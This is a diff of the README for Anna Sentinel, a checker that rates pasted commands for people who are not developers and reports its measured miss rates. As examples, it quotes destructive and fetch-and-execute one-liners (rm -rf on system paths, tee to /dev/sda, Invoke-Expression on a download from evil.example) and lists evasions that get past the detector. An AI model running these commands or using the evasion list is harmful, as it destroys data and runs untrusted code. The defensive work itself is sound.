@@ -2,6 +2,18 @@
 
 Anna Sentinel answers one question for people who are not developers: someone told me to paste this command or run this script, is it safe? Paste the text and get one verdict, DANGEROUS, RISKY or LOOKS OK, with the exact line it flagged, why in one sentence, and a safer way. It reads bash, zsh, PowerShell and Python. It normalizes the text, scores what it can do (fetch, execute, decode, exfiltrate, destroy, disable a defense, persist or gain privilege, hide itself) and can ask your Anna model for a second opinion that can only raise the verdict. It can miss things. The older developer tools stay: it parses Python with the standard library `ast` module and rejects dangerous imports and calls, compares claim strings against a source text, and attaches an HMAC checksum receipt to each audited snippet (signed with a public key unless you set your own). It runs as an MCP stdio server and as an Anna Executa plugin with a Schema v4 App Manifest. I built it for the [Anna AI App Builder Program](https://dorahacks.io/hackathon/anna-ai-app-builder).
 
+## How to use it
+
+The app is called Anna Sentinel. Its slug is `anna-sentinel` and its Anna app id is 1102. Version 1.1.2 is the version in review on the Anna Marketplace. The paste checker, `check_before_you_run`, arrives in version 1.2.0 and is not live yet.
+
+Once 1.2.0 is installed, you use it like this:
+
+1. In Anna, type `Anna Sentinel` and paste the command or script someone told you to run.
+2. Read the one word it answers with. DANGEROUS means do not run it. RISKY means read it closely first. LOOKS OK means it found nothing risky, which is not a promise that it is safe.
+3. Read the flagged line, the one sentence on why, and the safer way it suggests.
+
+**How often it is wrong.** On the last batch, written after Layer 1 was frozen and not tuned on, it rated 2 of 83 dangerous inputs LOOKS OK (2.4%) and 6 more only RISKY, and it flagged 2 of 48 harmless inputs. An earlier untuned batch missed 6 of 44 (13.6%). Expect misses. The full tables and the list of misses are under "Measured results". The AI second opinion in Layer 2 is optional, and how much it helps is not measured.
+
 ![Architecture](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/architecture_diagram.png)
 
 [Demo video](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/anna_sentinel_demo.mp4)
@@ -74,7 +86,7 @@ Before the first publish I activate developer access in the Developer Console at
 
 ## How it works
 
-0. **Check before you run.** `src/anna_sentinel/checker.py` cleans the pasted text (fences, `$` and `PS>` prompts), detects Python, PowerShell or shell, and returns a verdict. Python goes through `src/anna_sentinel/py_check.py`, which parses it with the standard library `ast` module (and `verifier_ast.py` for syntax errors and sandbox escapes) and answers in plain English. An ordinary import such as `requests` is LOOKS OK. Running another program is RISKY. Running downloaded or decoded text as code, `os.system` on a dangerous command, and unpickling downloaded data are DANGEROUS. `python -c` one-liners inside a shell paste are checked the same way. Shell and PowerShell go through `src/anna_sentinel/shell_rules.py`, a table of 44 rules. Each has an id, a regex, a severity, a one sentence reason and a safer way. Lines joined by a backslash or a pipe at either end are read as one, and text after an unquoted `#` is ignored. A download from an exact official installer address (for example `sh.rustup.rs` or `astral.sh`) is RISKY with an honest note, while a lookalike host such as `astral.sh.evil.com` stays DANGEROUS. Lines over 2000 characters and inputs over 50000 characters are never reported as LOOKS OK. Fence marks (three backticks) are removed but the rest of the line is kept.
+0. **Check before you run.** `src/anna_sentinel/checker.py` cleans the pasted text (fences, `$` and `PS>` prompts), detects Python, PowerShell or shell, and returns a verdict. Python goes through `src/anna_sentinel/py_check.py`, which parses it with the standard library `ast` module (and `verifier_ast.py` for syntax errors and sandbox escapes) and answers in plain English. An ordinary import such as `requests` is LOOKS OK. Running another program is RISKY. Running downloaded or decoded text as code, `os.system` on a dangerous command, and unpickling downloaded data are DANGEROUS. `python -c` one-liners inside a shell paste are checked the same way. Shell and PowerShell go through `src/anna_sentinel/shell_rules.py`, a table of 44 rules. Each has an id, a regex, a severity, a one sentence reason and a safer way. Lines joined by a backslash or a pipe at either end are read as one, and text after an unquoted `#` is ignored. A download from an exact official installer address (for example `sh.rustup.rs`, `astral.sh`, Homebrew, nvm or `starship.rs`) is LOOKS OK with a note that it still runs code you have not read, while a lookalike host such as `astral.sh.evil.com`, a redirect parameter or a disguised command name stays DANGEROUS. Lines over 2000 characters and inputs over 50000 characters are never reported as LOOKS OK. Fence marks (three backticks) are removed but the rest of the line is kept.
 1. **AST audit.** `src/anna_sentinel/verifier_ast.py` walks the parse tree. It blocks a list of modules (`os`, `subprocess`, `socket`, `ctypes`, `pickle` and others), including aliased and wildcard imports. It blocks calls such as `eval`, `exec`, `open` and `getattr`, a set of `os` execution functions, dunder attributes such as `__subclasses__` and `__mro__`, and `while True:` loops. The result lists violations and reports `elapsed_us` and `nodes_visited`.
 2. **Claim check.** `verify_claims_against_source` in `src/anna_sentinel/mock_hub.py` scores each claim by token overlap with the source text and flags a mismatch in negation. The MCP server can ask a model served by Ollama with `use_model=true`. That path needs a running Ollama server, is not covered by the offline tests, and is not offered in the Anna Executa.
 3. **Receipt.** `audit_code` returns a SHA-256 payload hash and an HMAC-SHA256 signature. `verify_receipt` recomputes both and compares with `hmac.compare_digest`. The key comes from `ANNA_SENTINEL_SECRET_KEY`. If that variable is unset the public key `anna-sentinel-dev-key` is used and the receipt says `signed_with_default_key: true`. Such a receipt can be forged by anyone, so it is a checksum and not an attestation. `check_before_you_run` returns no receipt.
@@ -82,31 +94,30 @@ Before the first publish I activate developer access in the Developer Console at
 
 ## Two layers
 
-**Layer 1 is automatic and runs on your machine.** `src/anna_sentinel/signals.py` first normalizes the text: it strips quotes and backslashes inside words, joins backslash-newline, folds fullwidth and lookalike letters, and collapses whitespace. It records whether that changed anything. Then it scores what the text can do: fetch, execute, decode, exfiltrate, destroy, disable a defense, persist or gain privilege, and hide itself (obfuscation). `src/anna_sentinel/py_signals.py` does the same for Python from the syntax tree. The combiner is small. Destroy, exfiltrate or disable a defense is DANGEROUS. Fetch plus execute or decode is DANGEROUS. Obfuscation plus anything else is DANGEROUS. One other capability alone is RISKY. LOOKS OK only when nothing fires. The 44 rules in `shell_rules.py` still run on the normalized text, and an exact official installer address (now including `starship.rs`) is RISKY with a note while a lookalike or a redirect parameter stays DANGEROUS.
+**Layer 1 is automatic and runs on your machine.** `src/anna_sentinel/signals.py` first normalizes the text: it strips quotes and backslashes inside words, joins backslash-newline, folds fullwidth and lookalike letters, and collapses whitespace. It records whether that changed anything. Then it scores what the text can do: fetch, execute, decode, exfiltrate, destroy, disable a defense, persist or gain privilege, and hide itself (obfuscation). `src/anna_sentinel/flow.py` reads the text one statement at a time, across `&&`, `;`, `|` and newlines. It remembers files that were fetched or decoded, so running one later is caught by `chmod +x`, `source`, `.`, `./file`, `nohup`, or `sh`, `bash`, `python`, `node` or `perl` on that file. Transparent prefixes such as `command`, `builtin`, `exec`, `env`, `nohup`, `sudo` and `time` are looked through. It also remembers a name built in a variable and used as a command, and a `cd` into home or the root before a wipe. `src/anna_sentinel/py_signals.py` does the same for Python from the syntax tree. The combiner is small. Destroy, exfiltrate, disable a defense, open a remote shell, add a user or replace a system program with a download is DANGEROUS. Fetch plus execute or decode is DANGEROUS. A secret read plus any send is DANGEROUS. Obfuscation plus anything else is DANGEROUS. One other capability alone is RISKY. LOOKS OK only when nothing fires. The 44 rules in `shell_rules.py` still run on the normalized text. Ordinary `systemctl enable` of a local unit and `Set-ExecutionPolicy RemoteSigned` stay RISKY or LOOKS OK as before.
 
 **Layer 2 is optional and asks your Anna model.** When the app host speaks Executa protocol v2 and offers sampling, `check_before_you_run` sends the pasted text as quoted data with a fixed system prompt (temperature 0, JSON reply, no extra context) and reads back a verdict and a one line reason. It is asked only when Layer 1 says LOOKS OK or RISKY. It can raise the verdict and it can never lower it. A DANGEROUS verdict from Layer 1 never calls it. Any problem (no sampling, a timeout of 20 seconds, a junk reply) leaves Layer 1 standing. The card says in plain words whether the AI was used and, when it raised the verdict, gives its reason. Sampling uses your Anna plan, see `PRIVACY.md`. The MCP stdio server is Layer 1 only. Protocol v1 hosts keep working.
 
 ### Measured results
 
-All numbers are from `uv run python tests/report_eval.py <file>` with Layer 1 alone. The AI is not involved.
+All numbers are from `uv run python tests/report_eval.py <file>` with Layer 1 alone. The AI is not involved. Four files, in the order I wrote them.
 
-Tuned on, `tests/eval_inputs.py` (152 dangerous, 71 harmless): 0 dangerous rated LOOKS OK and 0 harmless rated worse than LOOKS OK. With the capability signals switched off, 78 of the 152 come back LOOKS OK, so the signals carry the result.
+**1. Tuned on, `tests/eval_inputs.py` (152 dangerous, 71 harmless).** 0 dangerous rated LOOKS OK and 0 harmless rated worse than LOOKS OK. With the capability signals switched off, 78 of the 152 come back LOOKS OK, so the signals carry the result. This is not a measurement of new input, because I tuned on it.
 
 | class | cases | LOOKS OK | RISKY | DANGEROUS |
 |---|---|---|---|---|
 | fetch_execute | 21 | 0 | 1 | 20 |
 | decode_execute | 17 | 0 | 0 | 17 |
-| exfiltrate | 19 | 0 | 1 | 18 |
+| exfiltrate | 19 | 0 | 0 | 19 |
 | destroy | 22 | 0 | 0 | 22 |
 | disable_defense | 28 | 0 | 4 | 24 |
-| persist_or_privilege | 24 | 0 | 16 | 8 |
+| persist_or_privilege | 24 | 0 | 14 | 10 |
 | obfuscation | 21 | 0 | 2 | 19 |
 
-Fresh, `tests/fresh_inputs.py` (109 dangerous, 49 harmless), written after Layer 1 was frozen. The first run missed 10 of 109 dangerous inputs and falsely alarmed on 1 of 49 harmless ones. The misses were `lwp-download` then `perl`, `rm -rf ~/.*`, `rmdir /s /q C:\Windows\System32`, `diskpart /s`, `sudo rm -rf /System/Library`, `sudo ufw --force disable`, `Uninstall-WindowsFeature Windows-Defender`, a `defaults write` on the application firewall, a systemd unit copied and enabled, and a `ctypes.windll.advapi32` call. The false alarm was `echo "alias gs='git status'" >> ~/.bashrc`. I widened Layer 1 generically after that, so those numbers are no longer fresh. The same file now gives 0 of 109 and 0 of 49.
+**2. `tests/fresh_inputs.py` (109 dangerous, 49 harmless).** Written after Layer 1 was frozen at the first commit. The first run missed 10 of 109 dangerous inputs and falsely alarmed on 1 of 49 harmless ones. The misses were `lwp-download` then `perl`, `rm -rf ~/.*`, `rmdir /s /q C:\Windows\System32`, `diskpart /s`, `sudo rm -rf /System/Library`, `sudo ufw --force disable`, `Uninstall-WindowsFeature Windows-Defender`, a `defaults write` on the application firewall, a systemd unit copied and enabled, and a `ctypes.windll.advapi32` call. The false alarm was `echo "alias gs='git status'" >> ~/.bashrc`. I widened Layer 1 after that, so the file is no longer fresh. It now gives 0 of 109 and 0 of 49.
 
-Untuned, `tests/fresh_inputs_round3.py` (44 dangerous, 26 harmless), run after those fixes and not tuned on: 7 of 44 dangerous rated LOOKS OK (3 RISKY, 34 DANGEROUS), and 0 of 26 harmless falsely alarmed. This is the honest rate to expect on new input. The 7 misses are pinned in `tests/test_signals.py`:
+**3. `tests/fresh_inputs_round3.py` (44 dangerous, 26 harmless).** Written after those fixes and not tuned on when I wrote it. It first missed 7 of 44 (15.9%). The second round of fixes closed one of them as a side effect (a download run later), so it now misses 6 of 44 (13.6%), with 3 RISKY and 35 DANGEROUS, and 0 of 26 harmless flagged. The 6 misses are pinned in `tests/test_signals.py`:
 
-- `wget -qO /tmp/.k ... && chmod 700 /tmp/.k && nohup /tmp/.k &`
 - `sudo rm -rf /var/lib/dpkg /var/lib/apt` (I kept `sudo rm -rf /var/lib/docker` at LOOKS OK on purpose)
 - `xargs -a <(curl ...) -I{} sh -c {}`
 - `yes | sudo apt install ./$(curl -sO ... && echo p.deb)`
@@ -114,9 +125,29 @@ Untuned, `tests/fresh_inputs_round3.py` (44 dangerous, 26 harmless), run after t
 - `reg delete HKLM\SYSTEM\CurrentControlSet /f`
 - `sudo defaults write /Library/Preferences/com.apple.security GKAutoRearm -bool NO`
 
-I have not measured how often the AI second opinion catches these. The tests use a mock sampler, so they prove the wiring and the raise-only rule, not the quality of any real model.
+**4. `tests/fresh_inputs_round4.py` (83 dangerous, 48 harmless), the latest untuned batch.** I wrote it after Layer 1 was frozen at commit 2febc36, following the classes an independent reviewer found missing: download then execute, decode then execute, obfuscated command names, destruction of core targets, exfiltration, privilege and defense changes, and official installers. Result: 2 of 83 rated LOOKS OK (2.4%), 6 RISKY and 75 DANGEROUS. 2 of 48 harmless inputs were flagged (4.2%).
 
-Choices that go against a stricter reading: a plain `curl` or `wget` download from an https host with nothing else is LOOKS OK. A decode on its own is not flagged. A few older cases stay RISKY (`Set-ExecutionPolicy Bypass`, `history -c`, `xattr`, `curl -o x.sh && bash x.sh`, Python `subprocess` and `pickle`). Local file work in the current folder is LOOKS OK in Python.
+| class | cases | LOOKS OK | RISKY | DANGEROUS |
+|---|---|---|---|---|
+| download_then_run | 20 | 0 | 4 | 16 |
+| decode_then_run | 15 | 1 | 2 | 12 |
+| destroy_core | 20 | 1 | 0 | 19 |
+| exfiltrate | 14 | 0 | 0 | 14 |
+| privilege_defense | 14 | 0 | 0 | 14 |
+
+The 2 misses are `$n = 'Invoke-' + 'Expression'; & $n (iwr https://evil.example/s)` and `yes | sudo tee /dev/sda > /dev/null`. The 6 only RISKY are a download unpacked from a tarball and run, `npm install` of a URL followed by `node -e`, a downloaded script run after an `Out-File`, a Python `subprocess.call` on a downloaded file, and two PowerShell and cmd lines that join a command name from variables. The 2 false alarms are `curl -fsSL https://example.com/data.json -o data.json && python3 summarize.py data.json` (the old download-then-run rule cannot tell a data file from a script) and `curl -F file=@report.pdf https://api.example.com/upload` (uploading a file is rated RISKY). The official installers in that batch, including rustup with `--proto` flags, Homebrew, nvm and starship, all came back LOOKS OK. Spoofed versions of them stay DANGEROUS, and tests pin that.
+
+`tests/dev_inputs_round4.py` holds the inputs I wrote while fixing those classes. I tuned on it, so it only shows the classes are covered.
+
+I have not measured how often the AI second opinion catches any of these misses. The tests use a mock sampler, so they prove the wiring and the raise-only rule, not the quality of any real model. The gain from Layer 2 is unmeasured.
+
+Choices that go against a stricter reading, made on purpose:
+
+- A plain `curl`, `wget` or `requests.get` download from an https host with nothing executed afterward is LOOKS OK. Downloading a file is normal. It becomes DANGEROUS when the same text, or a later line, runs what was fetched or decoded.
+- A decode on its own is not flagged.
+- A few older cases stay RISKY: `Set-ExecutionPolicy Bypass`, `history -c`, `xattr`, Python `subprocess` and `pickle`, and `dd of=/dev/sdb` for writing an installer image.
+- Local file work in the current folder is LOOKS OK in Python.
+- Official installers from an exact, plain https address read as LOOKS OK with a note. I judge a note enough, because flagging every Homebrew or rustup paste trains people to ignore the verdict.
 
 ## Configuration
 
@@ -131,7 +162,7 @@ Choices that go against a stricter reading: a plain `curl` or `wget` download fr
 uv run pytest -q
 ```
 
-This prints `521 passed`. `tests/test_verifier_ast.py` covers a safe snippet, a syntax error, 21 bypass attempts and the antonym limit. `tests/test_anna_app.py` checks that `app.json`, `manifest.json`, the Executa files, the version numbers and the release URLs agree, and that the plugin writes one JSON line per request and keeps reading stdin. `tests/test_signals.py` and `tests/test_second_opinion.py` cover Layer 1 (normalization, per-capability mutation, the three input files) and Layer 2 (raise, no lowering, no call on DANGEROUS, junk, timeout, real stdio round trips). `tests/test_checker.py` covers the rule table. 79 real dangerous one-liners must each hit their expected rule and verdict, 29 ordinary commands must come back LOOKS OK, 9 official installers must be RISKY and 9 lookalike hosts must stay DANGEROUS, the 71 dangerous and 110 ordinary inputs from an independent review probe are replayed (three known misses are listed in the test, not hidden), display block limits are enforced on huge input, hostile long lines finish fast, and a mutant test deletes each of the 44 rules in turn and requires that some case gets a weaker verdict. `tests/test_sentinel_server.py` covers the MCP lifecycle, claims against a source text, a valid and a tampered receipt, the Executa calls, a check that MCP and Executa list the same tools and arguments, the manifest keys and the A2UI card.
+This prints `531 passed`. `tests/test_verifier_ast.py` covers a safe snippet, a syntax error, 21 bypass attempts and the antonym limit. `tests/test_anna_app.py` checks that `app.json`, `manifest.json`, the Executa files, the version numbers and the release URLs agree, and that the plugin writes one JSON line per request and keeps reading stdin. `tests/test_signals.py` and `tests/test_second_opinion.py` cover Layer 1 (normalization, per-capability mutation, the input files and their pinned misses) and Layer 2 (raise, no lowering, no call on DANGEROUS, junk, timeout, real stdio round trips). `tests/test_checker.py` covers the rule table. 79 real dangerous one-liners must each hit their expected rule and verdict, 29 ordinary commands must come back LOOKS OK, 9 official installers must be LOOKS OK with a note and 9 lookalike hosts must stay DANGEROUS, the 71 dangerous and 110 ordinary inputs from an independent review probe are replayed (three known misses are listed in the test, not hidden), display block limits are enforced on huge input, hostile long lines finish fast, and a mutant test deletes each of the 44 rules in turn and requires that some case gets a weaker verdict. `tests/test_sentinel_server.py` covers the MCP lifecycle, claims against a source text, a valid and a tampered receipt, the Executa calls, a check that MCP and Executa list the same tools and arguments, the manifest keys and the A2UI card.
 
 ## Limits
 
